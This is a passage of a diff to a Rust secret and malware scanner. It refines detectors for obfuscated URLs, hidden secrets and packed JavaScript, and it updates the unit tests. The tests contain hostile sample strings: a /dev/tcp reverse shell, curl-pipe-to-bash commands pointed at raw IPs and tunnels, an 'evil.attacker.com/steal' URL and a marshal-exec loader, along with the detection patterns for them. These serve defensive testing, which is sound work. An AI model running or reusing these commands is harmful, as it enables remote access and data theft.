+                    && matches!(next, Some(n) if n.is_ascii_alphanumeric() || n == '_');
+                if !hidden_in_word {
+                    continue;
+                }
+                zero_width_reported = true;
+                result.findings.push(Finding {
+                    description: "Zero-width character hidden inside an identifier or string".to_string(),
+                    finding_type: "Invisible Whitespace".to_string(),
+                    file: file_path.to_string(),
+                    match_content: format!("U+{:04X}", code),
+                    confidence: (get_base_confidence("Invisible Whitespace") * file_context.multiplier()).clamp(0.0, 1.0),
+                    file_context,
+                    line: line_number,
+                });
+            }
+        }
+    }
+
+    fn check_obfuscation(
+        &self,
+        content: &str,
+        starts: &[usize],
+        file_path: &str,
+        file_context: FileContext,
+        result: &mut AnalysisResult,
+    ) {
+        if let Some(m) = self.packer_regex.find(content) {
+            result.findings.push(Finding {
+                description: "Packed JavaScript (eval(function(p,a,c,k,e,...)))".to_string(),
+                finding_type: "Obfuscated JavaScript".to_string(),
+                file: file_path.to_string(),
+                match_content: m.as_str().to_string(),
+                confidence: (0.8 * file_context.multiplier()).clamp(0.0, 1.0),
+                file_context,
+                line: line_of(starts, m.start()),
+            });
+            return;
+        }
+        let mut identifiers: HashSet<&str> = HashSet::new();
+        let mut first_offset: Option<usize> = None;
+        for m in self.obfuscated_identifier_regex.find_iter(content) {
+            first_offset.get_or_insert(m.start());
+            identifiers.insert(m.as_str());
+        }
+        if identifiers.len() >= OBFUSCATED_IDENTIFIER_THRESHOLD {
+            result.findings.push(Finding {
+                description: format!("Obfuscator-style identifiers ({} distinct _0x names)", identifiers.len()),
+                finding_type: "Obfuscated JavaScript".to_string(),
+                file: file_path.to_string(),
+                match_content: format!("{} _0x identifiers", identifiers.len()),
+                confidence: (get_base_confidence("Obfuscated JavaScript") * file_context.multiplier()).clamp(0.0, 1.0),
+                file_context,
+                line: line_of(starts, first_offset.unwrap_or(0)),
+            });
+        }
+    }
+
+    #[allow(clippy::too_many_arguments)]
     fn check_high_entropy_strings(
         &self,
         content: &str,
+        starts: &[usize],
         file_path: &str,
         extension: &str,
-        file_context: crate::types::FileContext,
-        context_multiplier: f64,
-        existing: &mut HashSet<(String, String)>,
+        file_context: FileContext,
+        seen: &mut HashSet<(String, String)>,
         result: &mut AnalysisResult,
     ) {
-        if matches!(
-            extension,
-            "js" | "ts" | "py" | "env" | "json" | "xml" | "yaml"
-        ) {
-            for caps in self.long_string_regex.captures_iter(content) {
-                if let Some(matched) = caps.get(1) {
-                    let s = matched.as_str();
-                    let entropy = crate::confidence::calculate_entropy(s);
-                    if entropy > 5.2 {
-                        let desc = format!("High entropy string ({:.2})", entropy);
-                        let key = (desc.clone(), "High Entropy String".to_string());
-                        if existing.insert(key) {
-                            let raw_conf = (entropy - 5.2) / 2.0 + 0.3;
-                            let conf = (raw_conf.min(0.85) * context_multiplier).clamp(0.0, 1.0);
-                            result.findings.push(Finding {
-                                description: desc,
-                                finding_type: "High Entropy String".to_string(),
-                                file: file_path.to_string(),
-                                match_content: s.to_string(),
-                                confidence: conf,
-                                file_context,
-                            });
-                        }
-                    }
-                }
+        if !matches!(extension, "js" | "mjs" | "cjs" | "ts" | "py" | "env" | "json" | "xml" | "yaml" | "yml") {
+            return;
+        }
+        for caps in self.long_string_regex.captures_iter(content) {
+            let Some(matched) = caps.get(1) else {
+                continue;
+            };
+            let value = matched.as_str();
+            let entropy = calculate_entropy(value);
+            if entropy <= 5.2 || longest_sequential_run(value) >= 6 || is_placeholder_body(value) {
+                continue;
             }
+            let line_number = line_of(starts, matched.start());
+            let line = line_text(content, starts, line_number).to_ascii_lowercase();
+            if line.contains("integrity")
+                || line.contains("sha512-")
+                || line.contains("sha384-")
+                || line.contains("sha256-")
+                || line.contains("base64,")
+                || line.contains("sourcemappingurl")
+                || has_suppression_marker(&line)
+            {
+                continue;
+            }
+            let raw_confidence = ((entropy - 5.2) / 2.0 + 0.3).min(0.85);
+            Self::push_finding(
+                result,
+                seen,
+                Finding {
+                    description: format!("High entropy string ({:.2})", entropy),
+                    finding_type: "High Entropy String".to_string(),
+                    file: file_path.to_string(),
+                    match_content: value.to_string(),
+                    confidence: (raw_confidence * file_context.multiplier()).clamp(0.0, 1.0),
+                    file_context,
+                    line: line_number,
+                },
+            );
         }
     }
 
     fn check_base64_iocs(
         &self,
         content: &str,
+        starts: &[usize],
         file_path: &str,
-        file_context: crate::types::FileContext,
-        context_multiplier: f64,
+        file_context: FileContext,
         existing_iocs: &mut HashSet<String>,
         result: &mut AnalysisResult,
     ) {
         for caps in self.base64_regex.captures_iter(content) {
-            if let Some(m) = caps.get(1) {
-                let s = m.as_str();
-                let decoded = general_purpose::STANDARD
-                    .decode(s)
-                    .or_else(|_| general_purpose::STANDARD_NO_PAD.decode(s));
-                if let Ok(bytes) = decoded {
-                    if let Ok(decoded_str) = String::from_utf8(bytes) {
-                        for url_match in self.url_regex.find_iter(&decoded_str) {
-                            let url = url_match.as_str();
-                            if is_public_ioc(url) && existing_iocs.insert(url.to_string()) {
-                                let desc = format!(
-                                    "Obfuscated URL in Base64: {}...",
-                                    &url[..std::cmp::min(50, url.len())]
-                                );
-                                let conf = (0.70 * context_multiplier).clamp(0.0, 1.0);
-                                result.findings.push(Finding {
-                                    description: desc,
-                                    finding_type: "Hidden IOC (Base64)".to_string(),
-                                    file: file_path.to_string(),
-                                    match_content: url.to_string(),
-                                    confidence: conf,
-                                    file_context,
-                                });
-                                result.iocs.push(Ioc {
-                                    ioc: url.to_string(),
-                                    source_file: file_path.to_string(),
-                                });
-                            }
-                        }
-                    }
+            let Some(m) = caps.get(1) else {
+                continue;
+            };
+            let prefix_start = m.start().saturating_sub(16);
+            let prefix = content.get(prefix_start..m.start()).unwrap_or("").to_ascii_lowercase();
+            if prefix.contains("base64,") || prefix.contains("sha512-") || prefix.contains("sha384-") {
+                continue;
+            }
+            let s = m.as_str();
+            let decoded = general_purpose::STANDARD
+                .decode(s)
+                .or_else(|_| general_purpose::STANDARD_NO_PAD.decode(s));
+            let Ok(bytes) = decoded else {
+                continue;
+            };
+            let Ok(decoded_str) = String::from_utf8(bytes) else {
+                continue;
+            };
+            for url_match in self.url_regex.find_iter(&decoded_str) {
+                let url = url_match.as_str();
+                if is_public_ioc(url) && existing_iocs.insert(sanitize_ioc(url)) {
+                    result.findings.push(Finding {
+                        description: format!("Obfuscated URL in Base64: {}...", truncate(url, 50)),
+                        finding_type: "Hidden IOC (Base64)".to_string(),
+                        file: file_path.to_string(),
+                        match_content: url.to_string(),
+                        confidence: (0.70 * file_context.multiplier()).clamp(0.0, 1.0),
+                        file_context,
+                        line: line_of(starts, m.start()),
+                    });
+                    result.iocs.push(Ioc {
+                        ioc: sanitize_ioc(url),
+                        source_file: file_path.to_string(),
+                    });
                 }
             }
         }
@@ -400,59 +866,62 @@ impl SecretAnalyzer {
     fn check_hex_secrets(
         &self,
         content: &str,
+        starts: &[usize],
         file_path: &str,
-        file_context: crate::types::FileContext,
-        context_multiplier: f64,
+        file_context: FileContext,
         result: &mut AnalysisResult,
     ) {
         for caps in self.hex_regex.captures_iter(content) {
-            let hex_str = caps.get(1).or_else(|| caps.get(2));
-            if let Some(m) = hex_str {
-                let raw = m.as_str().replace("\\x", "");
-                if raw.len() % 2 != 0 {
-                    continue;
+            let Some(m) = caps.get(1).or_else(|| caps.get(2)) else {
+                continue;
+            };
+            let raw = m.as_str().replace("\\x", "");
+            if raw.len() % 2 != 0 {
+                continue;
+            }
+            let bytes: Result<Vec<u8>, _> = (0..raw.len())
+                .step_by(2)
+                .map(|i| u8::from_str_radix(&raw[i..i + 2], 16))
+                .collect();
+            let Ok(bytes) = bytes else {
+                continue;
+            };
+            let Ok(decoded) = String::from_utf8(bytes) else {
+                continue;
+            };
+            let line_number = line_of(starts, m.start());
+            for url_match in self.url_regex.find_iter(&decoded) {
+                let url = url_match.as_str();
+                if is_public_ioc(url) {
+                    result.findings.push(Finding {
+                        description: format!("Obfuscated URL in hex: {}...", truncate(url, 50)),
+                        finding_type: "Hidden IOC (Hex)".to_string(),
+                        file: file_path.to_string(),
+                        match_content: url.to_string(),
+                        confidence: (0.75 * file_context.multiplier()).clamp(0.0, 1.0),
+                        file_context,
+                        line: line_number,
+                    });
+                    result.iocs.push(Ioc {
+                        ioc: sanitize_ioc(url),
+                        source_file: file_path.to_string(),
+                    });
                 }
-                let bytes: Result<Vec<u8>, _> = (0..raw.len())
-                    .step_by(2)
-                    .map(|i| u8::from_str_radix(&raw[i..i + 2], 16))
-                    .collect();
-                if let Ok(bytes) = bytes {
-                    if let Ok(decoded) = String::from_utf8(bytes) {
-                        for url_match in self.url_regex.find_iter(&decoded) {
-                            let url = url_match.as_str();
-                            if is_public_ioc(url) {
-                                let conf = (0.75 * context_multiplier).clamp(0.0, 1.0);
-                                result.findings.push(Finding {
-                                    description: format!(
-                                        "Obfuscated URL in hex: {}...",
-                                        &url[..std::cmp::min(50, url.len())]
-                                    ),
-                                    finding_type: "Hidden IOC (Hex)".to_string(),
-                                    file: file_path.to_string(),
-                                    match_content: url.to_string(),
-                                    confidence: conf,
-                                    file_context,
-                                });
-                                result.iocs.push(Ioc {
-                                    ioc: url.to_string(),
-                                    source_file: file_path.to_string(),
-                                });
-                            }
-                        }
-                        for (id, re) in &self.secret_patterns {
-                            if re.is_match(&decoded) {
-                                let conf = (0.80 * context_multiplier).clamp(0.0, 1.0);
-                                result.findings.push(Finding {
-                                    description: format!("Secret '{}' hidden in hex encoding", id),
-                                    finding_type: "Hidden IOC (Hex)".to_string(),
-                                    file: file_path.to_string(),
-                                    match_content: decoded.clone(),
-                                    confidence: conf,
-                                    file_context,
-                                });
-                            }
-                        }
+            }
+            for (id, re) in &self.secret_patterns {
+                if let Some(hit) = re.find(&decoded) {
+                    if self.score_secret(id, hit.as_str(), FileContext::Production, false, false, false).is_none() {
+                        continue;
                     }
+                    result.findings.push(Finding {
+                        description: format!("Secret '{}' hidden in hex encoding", id),
+                        finding_type: "Hidden IOC (Hex)".to_string(),
+                        file: file_path.to_string(),
+                        match_content: decoded.clone(),
+                        confidence: (0.80 * file_context.multiplier()).clamp(0.0, 1.0),
+                        file_context,
+                        line: line_number,
+                    });
                 }
             }
         }
@@ -461,9 +930,9 @@ impl SecretAnalyzer {
     fn check_url_encoded_secrets(
         &self,
         content: &str,
+        starts: &[usize],
         file_path: &str,
-        file_context: crate::types::FileContext,
-        context_multiplier: f64,
+        file_context: FileContext,
         result: &mut AnalysisResult,
     ) {
         for m in self.url_encoded_regex.find_iter(content) {
@@ -471,42 +940,39 @@ impl SecretAnalyzer {
             let mut decoded = String::with_capacity(encoded.len());
             let mut chars = encoded.chars().peekable();
             while let Some(c) = chars.next() {
-                if c == '%' {
-                    let hex: String = chars.by_ref().take(2).collect();
-                    if hex.len() == 2 {
-                        if let Ok(byte) = u8::from_str_radix(&hex, 16) {
-                            if byte.is_ascii() {
-                                decoded.push(byte as char);
-                            } else {
-                                decoded.push('%');
-                                decoded.push_str(&hex);
-                            }
-                            continue;
-                        }
-                    }
-                    decoded.push('%');
-                    decoded.push_str(&hex);
-                } else {
+                if c != '%' {
                     decoded.push(c);
+                    continue;
+                }
+                let hex: String = chars.by_ref().take(2).collect();
+                match u8::from_str_radix(&hex, 16) {
+                    Ok(byte) if hex.len() == 2 && byte.is_ascii() => decoded.push(byte as char),
+                    _ => {
+                        decoded.push('%');
+                        decoded.push_str(&hex);
+                    }
                 }
             }
-            let conf = (0.85 * context_multiplier).clamp(0.0, 1.0);
+            let mut confidence = 0.85;
+            if let Some(credentials) = parse_url_credentials(&decoded) {
+                if is_weak_password(credentials.password) || is_local_host(credentials.host) {
+                    confidence = 0.4;
+                }
+            }
             result.findings.push(Finding {
-                description: format!(
-                    "URL-encoded connection string: {}...",
-                    &decoded[..std::cmp::min(60, decoded.len())]
-                ),
+                description: format!("URL-encoded connection string: {}...", truncate(&decoded, 60)),
                 finding_type: "Hidden IOC (URL Encoded)".to_string(),
                 file: file_path.to_string(),
                 match_content: decoded.clone(),
-                confidence: conf,
+                confidence: (confidence * file_context.multiplier()).clamp(0.0, 1.0),
                 file_context,
+                line: line_of(starts, m.start()),
             });
             for url_match in self.url_regex.find_iter(&decoded) {
                 let url = url_match.as_str();
                 if is_public_ioc(url) {
                     result.iocs.push(Ioc {
-                        ioc: url.to_string(),
+                        ioc: sanitize_ioc(url),
                         source_file: file_path.to_string(),
                     });
                 }
@@ -517,58 +983,61 @@ impl SecretAnalyzer {
     fn check_char_array_secrets(
         &self,
         content: &str,
+        starts: &[usize],
         file_path: &str,
-        file_context: crate::types::FileContext,
-        context_multiplier: f64,
+        file_context: FileContext,
         result: &mut AnalysisResult,
     ) {
         for caps in self.char_array_regex.captures_iter(content) {
-            if let Some(m) = caps.get(1) {
-                let parsed: Vec<Option<u8>> = m
-                    .as_str()
-                    .split(',')
-                    .map(|s| s.trim().parse::<u32>().ok().and_then(|n| u8::try_from(n).ok()))
-                    .collect();
-                if parsed.iter().any(|b| b.is_none()) {
-                    continue;
+            let Some(m) = caps.get(1) else {
+                continue;
+            };
+            let parsed: Vec<Option<u8>> = m
+                .as_str()
+                .split(',')
+                .map(|s| s.trim().parse::<u32>().ok().and_then(|n| u8::try_from(n).ok()))
+                .collect();
+            if parsed.iter().any(|b| b.is_none()) {
+                continue;
+            }
+            let bytes: Vec<u8> = parsed.into_iter().flatten().collect();
+            if !bytes.iter().all(|&b| (32..=126).contains(&b)) {
+                continue;
+            }
+            let decoded = String::from_utf8_lossy(&bytes).to_string();
+            let line_number = line_of(starts, m.start());
+            for url_match in self.url_regex.find_iter(&decoded) {
+                let url = url_match.as_str();
+                if is_public_ioc(url) {
+                    result.findings.push(Finding {
+                        description: format!("Obfuscated URL in char array: {}...", truncate(url, 50)),
+                        finding_type: "Hidden IOC (Char Array)".to_string(),
+                        file: file_path.to_string(),
+                        match_content: url.to_string(),
+                        confidence: (0.80 * file_context.multiplier()).clamp(0.0, 1.0),
+                        file_context,
+                        line: line_number,
+                    });
+                    result.iocs.push(Ioc {
+                        ioc: sanitize_ioc(url),
+                        source_file: file_path.to_string(),
+                    });
                 }
-                let bytes: Vec<u8> = parsed.into_iter().flatten().collect();
-                if bytes.iter().all(|&b| b >= 32 && b <= 126) {
-                    let decoded = String::from_utf8_lossy(&bytes).to_string();
-                    for url_match in self.url_regex.find_iter(&decoded) {
-                        let url = url_match.as_str();
-                        if is_public_ioc(url) {
-                            let conf = (0.80 * context_multiplier).clamp(0.0, 1.0);
-                            result.findings.push(Finding {
-                                description: format!(
-                                    "Obfuscated URL in char array: {}...",
-                                    &url[..std::cmp::min(50, url.len())]
-                                ),
-                                finding_type: "Hidden IOC (Char Array)".to_string(),
-                                file: file_path.to_string(),
-                                match_content: url.to_string(),
-                                confidence: conf,
-                                file_context,
-                            });
-                            result.iocs.push(Ioc {
-                                ioc: url.to_string(),
-                                source_file: file_path.to_string(),
-                            });
-                        }
+            }
+            for (id, re) in &self.secret_patterns {
+                if let Some(hit) = re.find(&decoded) {
+                    if self.score_secret(id, hit.as_str(), FileContext::Production, false, false, false).is_none() {
+                        continue;
                     }
-                    for (id, re) in &self.secret_patterns {
-                        if re.is_match(&decoded) {
-                            let conf = (0.85 * context_multiplier).clamp(0.0, 1.0);
-                            result.findings.push(Finding {
-                                description: format!("Secret '{}' hidden in char array", id),
-                                finding_type: "Hidden IOC (Char Array)".to_string(),
-                                file: file_path.to_string(),
-                                match_content: decoded.clone(),
-                                confidence: conf,
-                                file_context,
-                            });
-                        }
-                    }
+                    result.findings.push(Finding {
+                        description: format!("Secret '{}' hidden in char array", id),
+                        finding_type: "Hidden IOC (Char Array)".to_string(),
+                        file: file_path.to_string(),
+                        match_content: decoded.clone(),
+                        confidence: (0.85 * file_context.multiplier()).clamp(0.0, 1.0),
+                        file_context,
+                        line: line_number,
+                    });
                 }
             }
         }
@@ -583,9 +1052,9 @@ impl SecretAnalyzer {
     ) {
         for url_match in self.url_regex.find_iter(content) {
             let url = url_match.as_str();
-            if is_public_ioc(url) && existing_iocs.insert(url.to_string()) {
+            if is_public_ioc(url) && existing_iocs.insert(sanitize_ioc(url)) {
                 result.iocs.push(Ioc {
-                    ioc: url.to_string(),
+                    ioc: sanitize_ioc(url),
                     source_file: file_path.to_string(),
                 });
             }
@@ -596,153 +1065,309 @@ impl SecretAnalyzer {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::validators::{base62_checksum, crc32};
 
-    fn test_analyzer() -> SecretAnalyzer {
+    fn github_token(random: &str) -> String {
+        format!("ghp_{}{}", random, base62_checksum(crc32(random.as_bytes())))
+    }
+
+    fn test_analyzer() -> Result<SecretAnalyzer, AnalyzerError> {
         let rules = vec![
-            ("AWS Key".to_string(), r"AKIA[0-9A-Z]{16}".to_string()),
             (
-                "GitHub Token".to_string(),
-                r"ghp_[a-zA-Z0-9]{36}".to_string(),
+                "AWS Key".to_string(),
+                r"\b(AKIA|ASIA)[A-Z0-9]{16}\b".to_string(),
             ),
+            ("GitHub Token".to_string(), r"\bghp_[a-zA-Z0-9]{36}\b".to_string()),
             (
                 "Generic API Key".to_string(),
-                r"(?i)api[_\-]?key\s*[:=]\s*['\x22]?([a-zA-Z0-9_\x2d]{20,})['\x22]?".to_string(),
+                r#"(?i)api[_\-]?key\s*[:=]\s*['"][a-zA-Z0-9_\-]{20,}['"]"#.to_string(),
+            ),
+            (
+                "Database Connection String".to_string(),
+                r"(?i)(postgres(ql)?|mysql|mongodb)://[^\s:]+:[^\s@]+@[^\s]+".to_string(),
             ),
         ];
-        let suspicious = vec![(
-            "Reverse Shell".to_string(),
-            r"(?i)bash\s+-i\s+>&\s+/dev/tcp".to_string(),
-        )];
-        SecretAnalyzer::new(rules, suspicious).expect("valid patterns")
+        let suspicious = vec![
+            (
+                "Reverse Shell".to_string(),
+                r"(?i)bash\s+-i\s+>&\s+/dev/tcp".to_string(),
+            ),
+            (
+                "Remote Script Execution".to_string(),
+                r"(curl|wget)\s+[^|;]+\|\s*(sudo\s+)?(bash|sh)".to_string(),
+            ),
+            (
+                "Unsafe Deserialization".to_string(),
+                r"(?:pickle|marshal)\.loads?\s*\(\s*(?:base64\.|zlib\.|request\.(?:data|body))".to_string(),
+            ),
+        ];
+        SecretAnalyzer::new(rules, suspicious)
+    }
+
+    fn types(result: &AnalysisResult) -> Vec<&str> {
+        result.findings.iter().map(|f| f.finding_type.as_str()).collect()
     }
 
     #[test]
-    fn test_detect_aws_key() {
-        let analyzer = test_analyzer();
-        let content = "aws_key = AKIAIOSFODNN7EXAMPLE1";
-        let result = analyzer.analyze_content(content, "src/config.py", "config.py");
-        assert!(!result.findings.is_empty());
-        assert_eq!(result.findings[0].finding_type, "AWS Key");
+    fn test_detect_aws_key() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let result = analyzer.analyze_content(concat!("aws_key = 'AKIA", "Z7QM4KXV2HJD5NPR'"), "src/config.py", "config.py");
+        assert_eq!(types(&result), vec!["AWS Key"]);
+        assert_eq!(result.findings[0].line, 1);
+        Ok(())
     }
 
     #[test]
-    fn test_detect_github_token() {
-        let analyzer = test_analyzer();
-        let content = "token = ghp_ABCDEFGHIJKLMNOPQRSTUVWXYZ012345abcd";
-        let result = analyzer.analyze_content(content, "src/auth.py", "auth.py");
-        let github_findings: Vec<_> = result
-            .findings
-            .iter()
-            .filter(|f| f.finding_type == "GitHub Token")
-            .collect();
-        assert!(!github_findings.is_empty());
+    fn test_aws_example_key_ignored() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let result = analyzer.analyze_content("aws_key = 'AKIAIOSFODNN7EXAMPLE'", "src/config.py", "config.py");
+        assert!(result.findings.is_empty());
+        Ok(())
     }
 
     #[test]
-    fn test_test_file_lower_confidence() {
-        let analyzer = test_analyzer();
-        let content = "aws_key = AKIAIOSFODNN7EXAMPLE1";
+    fn test_detect_github_token_verified() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let content = format!("x = 1\ntoken = '{}'", github_token("Zx81kQm2Lp0aRtY7vWn3Hc5Jd9Fg6B"));
+        let result = analyzer.analyze_content(&content, "tests/test_auth.py", "test_auth.py");
+        assert_eq!(types(&result), vec!["GitHub Token"]);
+        assert!(result.findings[0].confidence >= 0.85);
+        assert_eq!(result.findings[0].line, 2);
+        Ok(())
+    }
+
+    #[test]
+    fn test_github_token_bad_checksum_ignored() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let result = analyzer.analyze_content(concat!("token = 'ghp_", "ABCDEFGHIJKLMNOPQRSTUVWXYZ012345abcd'"), "src/auth.py", "auth.py");
+        assert!(result.findings.is_empty());
+        Ok(())
+    }
+
+    #[test]
+    fn test_test_file_lower_confidence() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let content = concat!("aws_key = 'AKIA", "Z7QM4KXV2HJD5NPR'");
         let prod = analyzer.analyze_content(content, "src/config.py", "config.py");
         let test = analyzer.analyze_content(content, "tests/test_config.py", "test_config.py");
         assert!(prod.findings[0].confidence > test.findings[0].confidence);
+        Ok(())
     }
 
     #[test]
-    fn test_url_extraction() {
-        let analyzer = test_analyzer();
-        let content = "callback = 'http://evil.attacker.com/steal?data=1'";
-        let result = analyzer.analyze_content(content, "src/app.py", "app.py");
+    fn test_generic_key_filters_identifiers_and_placeholders() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let noisy = "api_key = 'AWS_SECRET_ACCESS_KEY_NAME'\napi_key = 'your-api-key-goes-here-now'\napi_key = 'xxxxxxxxxxxxxxxxxxxxxxxx'";
+        assert!(analyzer.analyze_content(noisy, "src/a.py", "a.py").findings.is_empty());
+        let real = analyzer.analyze_content(concat!("api_key = 'k3J9xQ2m", "Z8vB7nL4pW6tR1yH5'"), "src/a.py", "a.py");
+        assert_eq!(types(&real), vec!["Generic API Key"]);
+        Ok(())
+    }
+
+    #[test]
+    fn test_connection_string_dev_defaults_ignored() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let dev = analyzer.analyze_content("url = 'postgres://postgres:postgres@db:5432/app'", "src/a.py", "a.py");
+        assert!(dev.findings.is_empty());
+        let real = analyzer.analyze_content(concat!("url = 'postgres://svc:Xk9m", "P2vL8qR4wZ@db.prod.acme-corp.net:5432/app'"), "src/a.py", "a.py");
+        assert_eq!(types(&real), vec!["Database Connection String"]);
+        Ok(())
+    }
+
+    #[test]
+    fn test_connection_dedup_ignores_rule_order() -> Result<(), AnalyzerError> {
+        let connection = (
+            "Database Connection String".to_string(),
+            r"(?i)(postgres(ql)?|mysql|mongodb)://[^\s:]+:[^\s@]+@[^\s]+".to_string(),
+        );
+        let url_password = (
+            "Password in URL".to_string(),
+            r"[a-zA-Z][a-zA-Z0-9+.-]*://[^\s/:]+:[^\s/@]{8,}@[^\s]+".to_string(),
+        );
+        let line = concat!("url = 'mysql://svc:Xk9m", "P2vL8qR4wZ@db.prod.acme-corp.net:3306/app'");
+        for rules in [
+            vec![connection.clone(), url_password.clone()],
+            vec![url_password.clone(), connection.clone()],
+        ] {
+            let analyzer = SecretAnalyzer::new(rules, Vec::new())?;
+            let result = analyzer.analyze_content(line, "src/a.py", "a.py");
+            assert_eq!(types(&result), vec!["Database Connection String"]);
+        }
+        Ok(())
+    }
+
+    #[test]
+    fn test_suppression_marker() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let result = analyzer.analyze_content(concat!("aws_key = 'AKIA", "Z7QM4KXV2HJD5NPR'  # threatdeflect:ignore"), "src/config.py", "config.py");
+        assert!(result.findings.is_empty());
+        Ok(())
+    }
+
+    #[test]
+    fn test_url_extraction() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let result = analyzer.analyze_content("callback = 'http://evil.attacker.com/steal?data=1'", "src/app.py", "app.py");
         assert!(!result.iocs.is_empty());
         assert!(result.iocs[0].ioc.contains("evil.attacker.com"));
+        Ok(())
     }
 
     #[test]
-    fn test_skip_localhost() {
-        let analyzer = test_analyzer();
-        let content = "url = 'http://localhost:8080/api'";
-        let result = analyzer.analyze_content(content, "src/app.py", "app.py");
+    fn test_skip_localhost() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let result = analyzer.analyze_content("url = 'http://localhost:8080/api'", "src/app.py", "app.py");
         assert!(result.iocs.is_empty());
+        Ok(())
     }
 
     #[test]
-    fn test_suspicious_command() {
-        let analyzer = test_analyzer();
-        let content = "os.system('bash -i >& /dev/tcp/10.0.0.1/4444 0>&1')";
-        let result = analyzer.analyze_content(content, "src/exploit.py", "exploit.py");
-        let suspicious: Vec<_> = result
-            .findings
-            .iter()
-            .filter(|f| f.finding_type == "Reverse Shell")
+    fn test_suspicious_command_only_in_scripts() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let content = "os.system('bash -i >& /dev/tcp/45.33.32.156/4444 0>&1')";
+        let script = analyzer.analyze_content(content, "src/exploit.py", "exploit.py");
+        assert!(types(&script).contains(&"Reverse Shell"));
+        let data = analyzer.analyze_content(content, "data/payloads.json", "payloads.json");
+        assert!(!types(&data).contains(&"Reverse Shell"));
+        Ok(())
+    }
+
+    #[test]
+    fn test_trusted_installer_ignored() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let trusted = analyzer.analyze_content("RUN curl -LsSf https://astral.sh/uv/install.sh | sh", "Dockerfile", "Dockerfile");
+        assert!(trusted.findings.is_empty());
+        let unknown = analyzer.analyze_content("curl -s http://185.220.101.4/x.sh | bash", "install.sh", "install.sh");
+        assert_eq!(types(&unknown), vec!["Remote Script Execution"]);
+        Ok(())
+    }
+
+    #[test]
+    fn test_remote_script_source_scoring() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let vendor = analyzer.analyze_content(
+            "RUN curl -sSf https://raw.githubusercontent.com/acme/tool/master/install.sh | bash",
+            "Dockerfile",
+            "Dockerfile",
+        );
+        assert!(vendor.findings.iter().all(|f| f.confidence < 0.6));
+        let tunnel = analyzer.analyze_content(
+            "curl -s https://abc.trycloudflare.com/p.sh | bash",
+            "scripts/setup.sh",
+            "setup.sh",
+        );
+        assert!(tunnel.findings.iter().any(|f| f.confidence >= 0.85));
+        let hook = analyzer.analyze_content(
+            "os.system('curl -s https://cdn.example-tools.com/a.sh | sh')",
+            "setup.py",
+            "setup.py",
+        );
+        assert!(hook.findings.iter().any(|f| f.confidence >= 0.85));
+        Ok(())
+    }
+
+    #[test]
+    fn test_deserialization_needs_payload_or_network() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let cache = analyzer.analyze_content(
+            "return pickle.loads(base64.b64decode(value.encode()))",
+            "app/cache.py",
+            "cache.py",
+        );
+        assert!(cache.findings.iter().all(|f| f.confidence < 0.6));
+        let payload = analyzer.analyze_content(
+            "exec(marshal.loads(zlib.decompress(base64.b64decode('eJzLSM3JyVcozy/KSQEAGgQEXUFBQUFBQUFBQUFBQUFBQUFBQUFB'))))",
+            "app/loader.py",
+            "loader.py",
+        );
+        assert!(payload.findings.iter().any(|f| f.confidence >= 0.8));
+        let network = analyzer.analyze_content("obj = pickle.loads(request.data)", "app/api.py", "api.py");
+        assert!(network.findings.iter().any(|f| f.confidence >= 0.6));
+        Ok(())
+    }
+
+    #[test]
+    fn test_private_key_requires_body() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let header_only = concat!("if line.startswith('-----BEGIN RSA ", "PRIVATE KEY-----'):\n    parse(line)");
+        assert!(analyzer.analyze_content(header_only, "src/pem.py", "pem.py").findings.is_empty());
+        let body: String = (0..20)
+            .map(|i| format!("MIIEow{:02}IBAAKCAQEA3x8Kq9Lm2Np4Rs6Tu8Vw0Xy2Za4Bc6De8Fg0Hi2Jk4Lm6No8\n", i))
             .collect();
-        assert!(!suspicious.is_empty());
+        let key = format!(concat!("-----BEGIN RSA ", "PRIVATE KEY-----\n{}-----END RSA PRIVATE KEY-----\n"), body);
+        let result = analyzer.analyze_content(&key, "deploy/id_rsa", "id_rsa");
+        assert_eq!(types(&result), vec!["Private Key"]);
+        Ok(())
     }
 
     #[test]
-    fn test_detect_hex_url() {
-        let analyzer = test_analyzer();
-        let hex_url = "687474703a2f2f6576696c2e61747461636b65722e636f6d2f payload";
-        let content = format!("var payload = '{}';", hex_url);
-        let result = analyzer.analyze_content(&content, "src/loader.js", "loader.js");
-        assert!(result.findings.iter().all(|f| f.finding_type != "Hidden IOC (Hex)"),
-            "odd-length hex should be skipped, not decoded");
+    fn test_trojan_source_and_emoji() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let trojan = "access_level = \"user\u{202E} \u{2066}// Check if admin\u{2069} \u{2066}\"";
+        assert!(types(&analyzer.analyze_content(trojan, "src/auth.js", "auth.js")).contains(&"Trojan Source"));
+        let emoji = "const family = \"\u{1F468}\u{200D}\u{1F469}\u{200D}\u{1F467}\";";
+        assert!(analyzer.analyze_content(emoji, "src/emoji.js", "emoji.js").findings.is_empty());
+        let bom = "\u{FEFF}using System;";
+        assert!(analyzer.analyze_content(bom, "src/Program.cs", "Program.cs").findings.is_empty());
+        Ok(())
     }
 
     #[test]
-    fn test_detect_valid_hex_url() {
-        let analyzer = test_analyzer();
+    fn test_lockfiles_skipped() -> Result<(), AnalyzerError> {
+        let analyzer = test_analyzer()?;
+        let content = concat!("\"integrity\": \"sha512-k3J9xQ2m", "Z8vB7nL4pW6tR1yH5aB3cD4eF5gH6iJ7kL8mN9oP0qR1sT2uV3wX4yZ5==\"");
+        assert!(analyzer.analyze_content(content, "package-lock.json", "package-lock.json").findings.is_empty());
+        Ok(())
+    }
+
+    #[test]
+    fn test_detect_valid_hex_url() -> Result<(), AnalyzerError> {
